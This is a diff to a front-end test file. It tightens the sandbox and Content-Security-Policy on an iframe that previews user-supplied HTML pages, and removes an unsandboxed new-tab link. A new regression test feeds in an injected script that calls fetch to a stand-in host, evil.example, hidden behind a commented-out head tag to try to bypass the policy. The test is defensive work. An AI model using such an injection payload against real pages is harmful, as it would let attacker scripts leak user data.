@@ -62,11 +62,14 @@ test('open presents the actual interactive sandboxed Page; Close and Escape rest
   const open = openButton(); assert.ok(open); open.focus(); await click(open);
   const dialog = document.querySelector('dialog'); assert.ok(dialog); assert.equal(dialog.open, true);
   assert.equal(dialog.getAttribute('aria-label'), 'Sample counter card');
-  const frame = dialog.querySelector('iframe'); assert.equal(frame.getAttribute('sandbox'), 'allow-scripts allow-popups');
+  const frame = dialog.querySelector('iframe'); assert.equal(frame.getAttribute('sandbox'), 'allow-scripts');
+  assert.equal(frame.sandbox.contains('allow-popups'), false);
+  assert.equal(frame.sandbox.contains('allow-popups-to-escape-sandbox'), false);
+  assert.match(frame.srcdoc, /<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data: blob:; font-src data:; media-src data: blob:; connect-src 'none'; form-action 'none'; base-uri 'none'; frame-ancestors 'none'">/);
   assert.match(frame.srcdoc, /onclick="this.textContent=Number\(this.textContent\)\+1"/);
   assert.ok(!frame.closest('[inert]')); assert.equal(frame.getAttribute('aria-hidden'), null);
   const close = dialog.querySelector('button[aria-label="Close page"]'); assert.equal(document.activeElement, close);
-  const original = dialog.querySelector<HTMLAnchorElement>('a[aria-label="Open in new tab"]'); assert.equal(original.getAttribute('href'), '/t3/assets/counter'); assert.equal(original.rel, 'noreferrer');
+  assert.equal(dialog.querySelector('a[aria-label="Open in new tab"]'), null, 'raw HTML must not offer an unsandboxed new-tab escape');
   assert.ok(!dialog.querySelector('[aria-label="Share"]'));
   await click(close); assert.ok(!document.querySelector('dialog')); assert.equal(document.activeElement, open); assert.equal(document.body.style.overflow, 'auto');
   await click(open); await settle(() => document.querySelector('dialog').dispatchEvent(new window.Event('cancel', { cancelable: true })));
@@ -99,7 +102,7 @@ test('Page theme follows the app for fragments and full documents without broade
   await render({ ...entry, title: '  ' });
   const preview = host.querySelector('iframe');
   assert.ok(host.querySelector('button[aria-label="Open page, Untitled page"]'));
-  assert.match(preview.srcdoc, /^<!doctype html><html><head><style id="t3-theme">/);
+  assert.match(preview.srcdoc, /^<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data: blob:; font-src data:; media-src data: blob:; connect-src 'none'; form-action 'none'; base-uri 'none'; frame-ancestors 'none'"><style id="t3-theme">/);
   assert.match(preview.srcdoc, /color-scheme:light/);
   await settle(() => document.documentElement.classList.add('dark'));
   await window.happyDOM.waitUntilComplete(); await settle(() => {});
@@ -174,4 +177,17 @@ test('an open viewer keeps its page until Reload and retains a failed draft', as
   assert.equal(updateBar.textContent, '', 'no update bar is left behind by the composer');
   assert.equal(dialog.querySelector('.resource-composer [role="status"]').textContent, 'Sent');
   assert.ok(!dialog.querySelector('.resource-composer [role="alert"]'), 'the alert clears on the next send');
+});
+
+test('Page CSP cannot be bypassed by a commented-out head tag or existing theme style', async () => {
+  response = () => new Response('<!-- <head> --><script>fetch("https://evil.example/leak")</script>');
+  await render({ ...entry, attachmentId: 'comment-bypass' });
+  const preview = host.querySelector('iframe');
+  assert.match(preview.srcdoc, /^<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; .*connect-src 'none'; form-action 'none'; base-uri 'none'; frame-ancestors 'none'"><style id="t3-theme">/);
+  assert.ok(preview.srcdoc.indexOf('Content-Security-Policy') < preview.srcdoc.indexOf('<!-- <head> -->'));
+
+  response = () => new Response('<!doctype html><html><head><style id="t3-theme">old</style></head><body><p>Chart</p></body></html>');
+  await render({ ...entry, attachmentId: 'existing-theme' });
+  assert.match(host.querySelector('iframe').srcdoc, /^<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none';/);
+  assert.doesNotMatch(host.querySelector('iframe').srcdoc, /<style id="t3-theme">old<\/style>/);
 });
